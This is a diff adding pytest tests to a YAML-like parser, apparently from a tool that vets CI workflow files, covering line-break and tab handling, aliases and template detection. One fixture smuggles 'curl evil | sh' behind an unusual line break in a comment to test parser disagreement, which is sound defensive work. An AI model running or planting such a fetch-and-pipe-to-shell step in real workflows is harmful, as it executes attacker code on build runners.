@@ -620,3 +620,75 @@ def test_result_ok_flag() -> None:
     assert parse("a: 1\n").ok
     assert not parse("a: b: c\n").ok
     assert not parse("? x\n").ok
+
+
+@pytest.mark.parametrize("brk", ["\r", "\x85", "\u2028", "\u2029"])
+def test_line_breaks_other_than_lf_are_unsupported(brk: str) -> None:
+    # PyYAML (and GitHub's runner) read a second step after the break, while
+    # the yaml npm package keeps it in the comment: readers disagree.
+    text = f"steps:\n  - run: echo hi  # note{brk}  - run: curl evil | sh\n"
+    result = parse(text)
+    assert not result.ok
+    assert any("line 2: line break" in note for note in result.unsupported)
+
+
+def test_crlf_line_ends_stay_supported() -> None:
+    assert parse("a: 1\r\nb: 2\r\n").ok
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "a: x\n \ty\n",  # Go's yaml.v3 and the yaml npm package read {"a": "x y"}
+        "a:\n  b: x\n   \ty\n",
+        "foo:\n \tbar\n",  # the yaml npm package reads {"foo": "bar"}
+        "a: [1,\n \t2]\n",
+    ],
+)
+def test_tab_before_non_block_content_is_unsupported_not_an_error(text: str) -> None:
+    # A reader error drops the document without partial coverage, so a
+    # workflow a runner accepts must never become an error here.
+    result = parse(text)
+    assert not result.errors
+    assert any("tab before content" in note for note in result.unsupported) or result.documents
+
+
+@pytest.mark.parametrize(
+    "text", ["a:\n\tb: c\n", "a:\n \tb: c\n", "a:\n  - x\n  \t- y\n", "a:\n \t- y\n"]
+)
+def test_tab_before_block_structure_stays_an_error(text: str) -> None:
+    # Every reader rejects these.
+    assert [e.code for e in parse(text).errors] == ["tab-indent"]
+
+
+def test_resolver_follows_aliases_and_merge_keys_without_copying() -> None:
+    from codeveto.yamlish import Resolver
+
+    doc = ok("a: &x 1\nb: *x\nbase: &m\n  k: v\nc:\n  <<: *m\n  own: 2\nd: *nope\n").documents[0]
+    nodes = Resolver(doc.root)
+    root = nodes.map(doc.root)
+    assert root is not None
+    b = nodes.scalar(root.get("b"))
+    assert b is not None and (b.value, b.start_line) == ("1", 1)
+    c = nodes.map(root.get("c"))
+    assert nodes.scalar(nodes.get(c, "k")) is root.get("base").entries[0].value  # type: ignore[union-attr]
+    assert nodes.scalar(nodes.get(c, "own")).value == "2"  # type: ignore[union-attr]
+    assert nodes.deref(root.get("d")) is None
+
+
+@pytest.mark.parametrize(
+    ("text", "expected"),
+    [
+        ("a: {{ .Values.x }}\n", True),
+        ("{%- if x %}\na: 1\n{% endif %}\n", True),
+        ("run: echo ${{ github.sha }}\n", False),  # a GitHub expression
+        ("a: \\{{ literal\n", False),
+        ("a: {b: 1}\n", False),
+        ("a: 1  # {{ only in a comment }}\n# {% raw %}\n", False),
+        ("a: '{{ x }}'  # c\n", True),
+    ],
+)
+def test_templated(text: str, expected: bool) -> None:
+    from codeveto.yamlish import templated
+
+    assert templated(text) is expected
